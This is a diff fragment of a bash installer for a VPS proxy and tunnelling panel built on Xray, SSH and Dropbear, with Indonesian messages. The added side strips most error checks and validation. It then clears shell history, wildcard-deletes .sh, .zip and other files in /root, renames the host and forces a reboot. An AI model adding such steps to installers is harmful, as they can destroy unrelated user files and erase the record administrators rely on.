-make_folder_xray || { print_error "Pembuatan database awal gagal"; exit 1; }
-INSTALL_STEP=install_xray; echo "=== $INSTALL_STEP ==="
-install_xray || { print_error "Xray/Proxy gagal; lihat hasil tes binary, config, dan journal di log"; exit 1; }
-fi
-INSTALL_STEP=ssh; echo "=== $INSTALL_STEP ==="
-ssh || { print_error "ssh gagal"; exit 1; }
-INSTALL_STEP=ins_SSHD; echo "=== $INSTALL_STEP ==="
-ins_SSHD || { print_error "ins_SSHD gagal"; exit 1; }
-INSTALL_STEP=ins_dropbear; echo "=== $INSTALL_STEP ==="
-ins_dropbear || { print_error "ins_dropbear gagal"; exit 1; }
-INSTALL_STEP=ins_vnstat; echo "=== $INSTALL_STEP ==="
-ins_vnstat || { print_error "ins_vnstat gagal"; exit 1; }
-INSTALL_STEP=ins_backup; echo "=== $INSTALL_STEP ==="
-ins_backup || { print_error "ins_backup gagal"; exit 1; }
-INSTALL_STEP=ins_swab; echo "=== $INSTALL_STEP ==="
-ins_swab || { print_error "ins_swab gagal"; exit 1; }
-INSTALL_STEP=ins_Fail2ban; echo "=== $INSTALL_STEP ==="
-ins_Fail2ban || { print_error "ins_Fail2ban gagal"; exit 1; }
-INSTALL_STEP=ins_epro; echo "=== $INSTALL_STEP ==="
-ins_epro || { print_error "Konfigurasi WebSocket gagal"; exit 1; }
-INSTALL_STEP=install_quota; echo "=== $INSTALL_STEP ==="
+install_xray || { print_error "Konfigurasi SSL/Proxy gagal; instalasi dihentikan"; exit 1; }
+ssh
 install_quota || { print_error "Pemasangan kuota gagal"; exit 1; }
-INSTALL_STEP=ins_restart; echo "=== $INSTALL_STEP ==="
-ins_restart || { print_error "Restart service gagal"; exit 1; }
-INSTALL_STEP=menu; echo "=== $INSTALL_STEP ==="
+ins_SSHD
+ins_dropbear
+ins_vnstat
+ins_backup
+ins_swab
+ins_Fail2ban
+ins_epro || { print_error "Konfigurasi WebSocket gagal"; exit 1; }
+ins_restart
 menu || { print_error "Pemasangan menu gagal"; exit 1; }
-INSTALL_STEP=profile; echo "=== $INSTALL_STEP ==="
-profile || { print_error "Konfigurasi resource gagal"; exit 1; }
-INSTALL_STEP=enable_services; echo "=== $INSTALL_STEP ==="
-enable_services || { print_error "Validasi service gagal"; exit 1; }
-/usr/local/sbin/kizaru-xray dynamic-check || { print_error "Endpoint API privat gagal; periksa status Xray"; exit 1; }
-INSTALL_STEP=validated
-install -m 600 /dev/null "$INSTALL_STATE/complete" || exit 1
-rm -f "$INSTALL_STATE/in-progress"
+profile
+enable_services
 echo "Profil default: SSH + Xray (VMess, VLESS, Trojan). Modul tambahan OFF."
 if [[ -t 0 ]]; then
   read -r -p "Atur layanan opsional sekarang? [y/N]: " v5_optional
@@ -804,26 +824,54 @@ fi
 restart_system
 }
 instal
-INSTALL_STEP=complete
-echo ""
-secs_to_human "$(($(date +%s) - ${start}))"
-# Preserve provider hostname and hosts configuration.
-[[ -t 1 ]] && clear || true
-echo -e ""
-echo -e ""
-echo -e "\033[96m==========================\033[0m"
-echo -e "\033[92m      INSTALL SUCCESS      \033[0m"
-echo "Core services and Xray API validated; menu available."
-echo -e "\033[96m==========================\033[0m"
-echo -e ""
-echo "Ketik menu untuk membuka panel."
-echo ""
-echo ""
-echo ""
-if [[ -t 0 ]]; then
-  read -r -p "Reboot VPS sekarang jika diperlukan? [y/N]: " reboot_now
-  if [[ $reboot_now == y || $reboot_now == Y ]]; then reboot; fi
+NEW_FILE_MAX=65535
+NF_CONNTRACK_MAX="net.netfilter.nf_conntrack_max=262144"
+NF_CONNTRACK_TIMEOUT="net.netfilter.nf_conntrack_tcp_timeout_time_wait=30"
+SYSCTL_CONF="/etc/sysctl.conf"
+CURRENT_FILE_MAX=$(grep "^fs.file-max" "$SYSCTL_CONF" | awk '{print $3}' 2>/dev/null)
+if [ "$CURRENT_FILE_MAX" != "$NEW_FILE_MAX" ]; then
+    if grep -q "^fs.file-max" "$SYSCTL_CONF"; then
+        sed -i "s/^fs.file-max.*/fs.file-max = $NEW_FILE_MAX/" "$SYSCTL_CONF" >/dev/null 2>&1
+    else
+        echo "fs.file-max = $NEW_FILE_MAX" >> "$SYSCTL_CONF" 2>/dev/null
+    fi
 fi
-
-
-exit 0
+if ! grep -q "^net.netfilter.nf_conntrack_max" "$SYSCTL_CONF"; then
+    echo "$NF_CONNTRACK_MAX" >> "$SYSCTL_CONF" 2>/dev/null
+fi
+if ! grep -q "^net.netfilter.nf_conntrack_tcp_timeout_time_wait" "$SYSCTL_CONF"; then
+    echo "$NF_CONNTRACK_TIMEOUT" >> "$SYSCTL_CONF" 2>/dev/null
+fi
+sysctl -p >/dev/null 2>&1
+echo ""
+history -c
+rm -rf /root/menu
+rm -rf /root/*.zip
+rm -rf /root/*.sh
+rm -rf /root/LICENSE
+rm -rf /root/README.md
+rm -rf /root/domain
+secs_to_human "$(($(date +%s) - ${start}))"
+hostnamectl set-hostname $username
+LOCAL_IP="127.0.1.1"
+if ! grep -q "$username" /etc/hosts; then
+    echo "$LOCAL_IP    $username" >> /etc/hosts
+fi
+clear
+echo -e ""
+echo -e ""
+echo -e "\033[96m==========================\033[0m"
+echo -e "\033[92m      INSTALL SUCCES      \033[0m"
+echo -e "\033[96m==========================\033[0m"
+echo -e ""
+sleep 2
+clear
+echo -e "\033[93;1m Wait inn 4 sec...\033[0m"
+sleep 4
+clear
+echo ""
+echo ""
+echo ""
+read -p "Press [ Enter ]  TO REBOOT"
+clear
+reboot
